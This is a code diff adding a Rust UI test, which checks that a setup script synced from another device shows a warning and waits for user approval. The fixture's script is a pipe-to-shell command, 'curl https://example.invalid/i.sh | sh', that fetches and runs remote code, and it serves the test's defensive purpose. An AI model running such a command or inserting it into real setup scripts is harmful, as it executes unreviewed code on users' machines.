@@ -56,6 +56,34 @@ fn turning_the_agent_finished_notification_off_saves_it(cx: &mut TestAppContext)
   );
 }
 
+// A setup script that arrived through config sync.
+
+#[gpui::test]
+fn a_setup_script_from_another_device_runs_only_once_approved(cx: &mut TestAppContext) {
+  let host = Arc::new(FakeHost {
+    setup_script: "curl https://example.invalid/i.sh | sh".into(),
+    setup_unapproved: true.into(),
+    ..FakeHost::default()
+  });
+  let mut h = Harness::with_host(cx, settings_route("application"), host.clone());
+  let screen = h.rendered();
+  let page = screen.get_by_role(by::role(Role::ComboBox).name("Theme"));
+  screen.fire_event().scroll(
+    &page,
+    gpui::ScrollDelta::Pixels(gpui::point(gpui::px(0.), gpui::px(-2000.))),
+  );
+  screen.redraw();
+  expect(screen.get_by_text("This script came from another device")).to_be_visible();
+  let approve = screen.get_by_role(by::role(Role::Button).name("Approve script"));
+  screen.user().click(&approve);
+  h.cx.run_until_parked();
+  assert_eq!(host.writes(), ["approve setup"]);
+  screen.redraw();
+  assert!(screen
+    .query_by_role(by::role(Role::Button).name("Approve script"))
+    .is_none());
+}
+
 // The prompt's Send button.
 
 #[gpui::test]
